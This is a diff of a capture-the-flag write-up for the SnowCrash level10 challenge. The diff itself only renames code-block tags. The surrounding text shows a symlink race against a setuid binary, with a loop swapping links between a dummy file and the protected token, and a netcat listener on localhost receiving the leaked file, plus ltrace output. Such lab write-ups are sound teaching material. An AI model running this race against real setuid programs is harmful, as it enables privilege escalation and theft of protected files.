@@ -1,6 +1,6 @@
 # Abstract
 
-```shell
+```console
 level10@SnowCrash:~$ touch /tmp/file
 level10@SnowCrash:~$ chmod 777 /tmp/file
 level10@SnowCrash:~$ while true; do ln -sf /tmp/file /tmp/link; ln -sf ~/token/link; done
@@ -14,11 +14,14 @@ level10@SnowCrash:~$ nc -lk 6969
 
 ## Initial indications
 
-```shell
+```console
 level10@SnowCrash:~$ ls -l
 total 16
 -rwsr-sr-x+ 1 flag10 level10 10817 Mar  5  2016 level10
 -rw-------  1 flag10 flag10     26 Mar  5  2016 token
+```
+
+```console
 level10@SnowCrash:~$ find / -user flag10 -print 2>/dev/null
 level10@SnowCrash:~$
 ```
@@ -28,7 +31,7 @@ As already seen in previous chapters we have an executable `level10` with the su
 
 Let us now try to run the executable and see if we get additional hints:
 
-```shell
+```console
 level10@SnowCrash:~$ ltrace ./level10
 __libc_start_main(0x80486d4, 1, 0xbffff7b4, 0x8048970, 0x80489e0 <unfinished ...>
 printf("%s file host\n\tsends file to ho"..., "./level10"./level10 file host
@@ -43,7 +46,7 @@ The executable needs more arguments passed by us (`file`, `host`).
 
 Let's try out `token` and `localhost` as arguments:
 
-```shell
+```console
 level10@SnowCrash:~$ ltrace ./level10 token 127.0.0.1
 __libc_start_main(0x80486d4, 3, 0xbffff7a4, 0x8048970, 0x80489e0 <unfinished ...>
 access("token", 4)                                                             = -1
@@ -62,7 +65,7 @@ echo banana > /tmp/file
 
 and rerun the binary with it. 
 
-```shell
+```console
 level10@SnowCrash:~$ ltrace ./level10 /tmp/file 127.0.0.1
 __libc_start_main(0x80486d4, 3, 0xbffff774, 0x8048970, 0x80489e0 <unfinished ...>
 access("/tmp/file", 4)                                                                  = 0
@@ -79,7 +82,7 @@ exit(1 <unfinished ...>
 ```
 As we can't connect to the host, we need to run something to actually connect to on `port 6969` as the `fflush` call shows us. Let's open a new TTY and run [netcat in listen mode on 6969](https://github.com/hennneh/snow-crash/wiki/Commands-and-Tools#netcat-port-listening) there and rerun the binary. 
 
-```shell
+```console
 on TTY2 --->
 level10@SnowCrash:~$ nc -l 6969
 .*( )*.
@@ -115,7 +118,7 @@ done
 
 Now we need to open a third TTY, where we run `nc` and [keep listening after a successful connection](https://github.com/hennneh/snow-crash/wiki/Commands-and-Tools#netcat-port-listening). 
 
-```shell
+```console
 level10@SnowCrash:~$ nc -lk 6969
 [...]
 .*( )*.
